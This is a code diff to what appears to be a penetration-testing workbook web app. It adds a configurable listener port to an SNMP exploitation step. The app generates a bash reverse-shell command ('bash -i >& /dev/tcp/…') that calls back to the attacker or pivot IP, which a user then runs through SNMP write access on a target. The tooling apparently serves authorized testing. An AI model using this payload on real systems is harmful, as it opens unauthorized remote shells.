@@ -1027,6 +1027,7 @@ function sub(text,cred,item,opts){
   if(baseId(item?.id)==='v6-exp-snmp'&&snmpPayload){
     out=out.replace(/<REVSHELL>/g,()=>snmpPayload.replaceAll("'", "'\\''"));
   }
+  if(baseId(item?.id)==='v6-exp-snmp')out=out.replace(/<SNMP_PORT>/g,()=>snmpListenerPort(w));
   return out;
 }
 function machineCreds(w){
@@ -1518,9 +1519,14 @@ const PHASE_BANNERS={
     prereqGo:['Standalone: Service Enumeration','← Service Enumeration']},
 };
 function shellQuoteSnmpCommunity(value){return "'"+value.replaceAll("'", "'\\''")+"'"}
+function snmpListenerPort(w){
+  const port=String(w.snmpPort||'4444').trim();
+  return /^\d+$/.test(port)&&Number(port)>0&&Number(port)<65536?port:'<SNMP_PORT>';
+}
 function snmpSuggestedPayload(w){
   const address=pivotEnabled(w)?(w.callbackIp||'').trim():(w.attacker||'').trim();
-  return validWorkbookIPv4(address)?'bash -i >& /dev/tcp/'+address+'/4444 0>&1':'';
+  const port=snmpListenerPort(w);
+  return validWorkbookIPv4(address)&&port!=='<SNMP_PORT>'?'bash -i >& /dev/tcp/'+address+'/'+port+' 0>&1':'';
 }
 function snmpInventoryPanel(w,item){
   const panel=el('div',null,'snmp-inventory');
@@ -1535,11 +1541,19 @@ function snmpInventoryPanel(w,item){
   const payloadLabel=el('label','Payload command ');
   const payload=el('input');
   payload.type='text';
+  payload.className='snmp-payload';
   payload.autocomplete='off';
   payload.placeholder='Command to run if write access works';
   payload.value=w.snmpPayload||snmpSuggestedPayload(w);
   payloadLabel.append(payload);
-  panel.append(label,payloadLabel,el('p','Payload uses the callback IP when pivoting, otherwise the attacker IP, on port 4444. Edit it if needed.'));
+  const portLabel=el('label','Listener port ');
+  const portInput=el('input');
+  portInput.type='text';
+  portInput.className='snmp-listener-port';
+  portInput.inputMode='numeric';
+  portInput.value=w.snmpPort||'4444';
+  portLabel.append(portInput);
+  panel.append(label,portLabel,payloadLabel,el('p','Payload uses the callback IP when pivoting, otherwise the attacker IP. The listener uses the same port.'));
   const buttons=[];
   const previews=[];
   const quote=shellQuoteSnmpCommunity;
@@ -1578,7 +1592,16 @@ function snmpInventoryPanel(w,item){
     save();
     renderChecklist();
     const card=[...document.querySelectorAll('.task-card')].find(node=>node.dataset.id===item.id);
-    const next=card?.querySelector('.sec-snmp-community input[type="text"]');
+    const next=card?.querySelector('.snmp-payload');
+    if(next){next.focus({preventScroll:true});next.setSelectionRange(start,end)}
+  };
+  portInput.oninput=()=>{
+    const start=portInput.selectionStart,end=portInput.selectionEnd;
+    w.snmpPort=portInput.value;
+    save();
+    renderChecklist();
+    const card=[...document.querySelectorAll('.task-card')].find(node=>node.dataset.id===item.id);
+    const next=card?.querySelector('.snmp-listener-port');
     if(next){next.focus({preventScroll:true});next.setSelectionRange(start,end)}
   };
   refresh();
